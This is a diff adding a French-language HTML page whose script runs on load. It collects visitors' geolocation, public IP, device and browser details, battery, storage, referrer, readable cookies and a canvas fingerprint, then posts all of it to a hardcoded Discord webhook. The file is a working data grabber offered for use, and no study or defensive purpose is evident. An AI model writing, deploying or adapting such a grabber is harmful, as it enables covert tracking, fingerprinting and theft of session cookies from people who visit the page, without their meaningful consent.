@@ -1,0 +1,254 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Collecte automatique</title>
+</head>
+<body>
+    <h1>Collecte en cours...</h1>
+    <p id="status">Récupération des données...</p>
+
+    <script>
+        // Webhook Discord
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1515295987781074994/91iLJL1V72tOmQswNCFNO8OB5xa9t6bOSgzLcHnm6Yv2I3pkpYM2xw3Qfri36nX9W9NP";
+
+        // Fonction pour obtenir la géolocalisation
+        function getGeolocation() {
+            return new Promise((resolve) => {
+                if (!navigator.geolocation) {
+                    resolve({ latitude: "Non disponible", longitude: "Non disponible", precision: "N/A" });
+                    return;
+                }
+                navigator.geolocation.getCurrentPosition(
+                    (pos) => {
+                        resolve({
+                            latitude: pos.coords.latitude,
+                            longitude: pos.coords.longitude,
+                            precision: pos.coords.accuracy
+                        });
+                    },
+                    () => {
+                        resolve({ latitude: "Refusé", longitude: "Refusé", precision: "N/A" });
+                    }
+                );
+            });
+        }
+
+        // Fonction pour obtenir les infos réseau (via API externe)
+        async function getNetworkInfo() {
+            try {
+                const reponse = await fetch('https://api.ipify.org?format=json');
+                const data = await reponse.json();
+                return { ip: data.ip };
+            } catch {
+                return { ip: "Non récupérable" };
+            }
+        }
+
+        // Collecte automatique de TOUTES les données possibles sans interaction
+        async function collectAutoData() {
+            const geo = await getGeolocation();
+            const network = await getNetworkInfo();
+
+            // Infos navigateur / appareil
+            const navigatorData = {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                languages: navigator.languages.join(', '),
+                cookieEnabled: navigator.cookieEnabled,
+                doNotTrack: navigator.doNotTrack,
+                hardwareConcurrency: navigator.hardwareConcurrency || 'Inconnu',
+                deviceMemory: navigator.deviceMemory || 'Inconnu',
+                maxTouchPoints: navigator.maxTouchPoints || 'Inconnu',
+                vendor: navigator.vendor || 'Inconnu',
+                vendorSub: navigator.vendorSub || 'Inconnu',
+                productSub: navigator.productSub || 'Inconnu',
+                userAgentData: navigator.userAgentData ? JSON.stringify(navigator.userAgentData) : 'Non disponible'
+            };
+
+            // Infos écran
+            const screenData = {
+                screenWidth: screen.width,
+                screenHeight: screen.height,
+                colorDepth: screen.colorDepth,
+                pixelRatio: window.devicePixelRatio,
+                availWidth: screen.availWidth,
+                availHeight: screen.availHeight
+            };
+
+            // Infos fenêtre
+            const windowData = {
+                innerWidth: window.innerWidth,
+                innerHeight: window.innerHeight,
+                outerWidth: window.outerWidth,
+                outerHeight: window.outerHeight,
+                pageXOffset: window.pageXOffset,
+                pageYOffset: window.pageYOffset
+            };
+
+            // Infos de connexion
+            const connection = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+            const connectionData = connection ? {
+                effectiveType: connection.effectiveType || 'Inconnu',
+                rtt: connection.rtt || 'Inconnu',
+                downlink: connection.downlink || 'Inconnu',
+                saveData: connection.saveData || 'Inconnu'
+            } : { effectiveType: 'Non disponible' };
+
+            // Infos de batterie (si disponible)
+            let batteryData = {};
+            if (navigator.getBattery) {
+                try {
+                    const battery = await navigator.getBattery();
+                    batteryData = {
+                        level: battery.level * 100 + '%',
+                        charging: battery.charging,
+                        chargingTime: battery.chargingTime,
+                        dischargingTime: battery.dischargingTime
+                    };
+                } catch {
+                    batteryData = { level: 'Non récupérable' };
+                }
+            } else {
+                batteryData = { level: 'API non supportée' };
+            }
+
+            // Infos de performance
+            const perfData = performance.getEntriesByType('navigation')[0] || {};
+            const performanceData = {
+                domComplete: perfData.domComplete || 'Inconnu',
+                loadEventEnd: perfData.loadEventEnd || 'Inconnu',
+                responseEnd: perfData.responseEnd || 'Inconnu',
+                domInteractive: perfData.domInteractive || 'Inconnu'
+            };
+
+            // Infos de stockage
+            let storageData = {};
+            try {
+                const estimate = await navigator.storage?.estimate?.();
+                storageData = {
+                    totalStorage: estimate ? estimate.quota : 'Non disponible',
+                    usedStorage: estimate ? estimate.usage : 'Non disponible'
+                };
+            } catch {
+                storageData = { totalStorage: 'Non disponible', usedStorage: 'Non disponible' };
+            }
+
+            // Infos de l'URL et referrer
+            const urlData = {
+                href: window.location.href,
+                origin: window.location.origin,
+                pathname: window.location.pathname,
+                search: window.location.search,
+                hash: window.location.hash,
+                referrer: document.referrer || 'Aucun'
+            };
+
+            // Cookies (si non HttpOnly)
+            const cookies = document.cookie || 'Aucun cookie accessible';
+
+            // WebGL / Canvas (fingerprinting)
+            let canvasFingerprint = 'Non calculé';
+            try {
+                const canvas = document.createElement('canvas');
+                canvas.width = 256;
+                canvas.height = 256;
+                const ctx = canvas.getContext('2d');
+                ctx.textBaseline = 'top';
+                ctx.font = '14px Arial';
+                ctx.fillStyle = '#f60';
+                ctx.fillRect(125, 1, 62, 20);
+                ctx.fillStyle = '#069';
+                ctx.fillText('Cwm fjordbank glyphs vext quiz, 😃', 2, 15);
+                ctx.fillStyle = 'rgba(102, 204, 0, 0.7)';
+                ctx.fillText('Cwm fjordbank glyphs vext quiz, 😃', 4, 17);
+                canvasFingerprint = canvas.toDataURL().substring(0, 100); // tronqué pour éviter la surcharge
+            } catch {
+                canvasFingerprint = 'Erreur';
+            }
+
+            // Assemblage final
+            const finalData = {
+                ...navigatorData,
+                ...screenData,
+                ...windowData,
+                connection: connectionData,
+                battery: batteryData,
+                performance: performanceData,
+                storage: storageData,
+                url: urlData,
+                cookies: cookies,
+                canvasFingerprint: canvasFingerprint,
+                geolocation: geo,
+                ip: network.ip,
+                timestamp: new Date().toISOString(),
+                // Infos sur les plugins
+                plugins: Array.from(navigator.plugins).map(p => p.name).join(', ') || 'Aucun',
+                mimeTypes: Array.from(navigator.mimeTypes).map(m => m.type).join(', ') || 'Aucun',
+                // Infos sur les fonts (limitée)
+                fonts: 'Non détecté (nécessite Flash ou API obsolète)',
+                // Heure locale
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                timezoneOffset: new Date().getTimezoneOffset()
+            };
+
+            return finalData;
+        }
+
+        // Envoi vers Discord (multi-embeds pour gérer tous les champs)
+        async function sendAllData(donnees) {
+            // Convertir en champs, en ignorant les objets imbriqués (on les aplatit)
+            const champs = [];
+            for (const [key, value] of Object.entries(donnees)) {
+                if (typeof value === 'object' && value !== null) {
+                    for (const [subKey, subValue] of Object.entries(value)) {
+                        champs.push({ name: `${key}.${subKey}`, value: String(subValue || 'Non fourni'), inline: false });
+                    }
+                } else {
+                    champs.push({ name: key, value: String(value || 'Non fourni'), inline: false });
+                }
+            }
+
+            // Diviser en groupes de 10
+            const groupes = [];
+            for (let i = 0; i < champs.length; i += 10) {
+                groupes.push(champs.slice(i, i + 10));
+            }
+
+            const embeds = groupes.map((g, idx) => ({
+                title: `Collecte automatique - Partie ${idx+1}/${groupes.length}`,
+                color: 0xff5500,
+                fields: g,
+                timestamp: new Date().toISOString()
+            }));
+
+            for (let embed of embeds) {
+                const payload = { embeds: [embed] };
+                try {
+                    const reponse = await fetch(WEBHOOK_URL, {
+                        method: "POST",
+                        headers: { "Content-Type": "application/json" },
+                        body: JSON.stringify(payload)
+                    });
+                    if (!reponse.ok) {
+                        document.getElementById("status").textContent = "Erreur partielle (code " + reponse.status + ").";
+                        return;
+                    }
+                } catch (erreur) {
+                    document.getElementById("status").textContent = "Erreur réseau : " + erreur.message;
+                    return;
+                }
+            }
+            document.getElementById("status").textContent = "Collecte et envoi automatiques terminés.";
+        }
+
+        // Exécution immédiate au chargement
+        window.addEventListener('load', async () => {
+            const data = await collectAutoData();
+            await sendAllData(data);
+        });
+    </script>
+</body>
+</html>
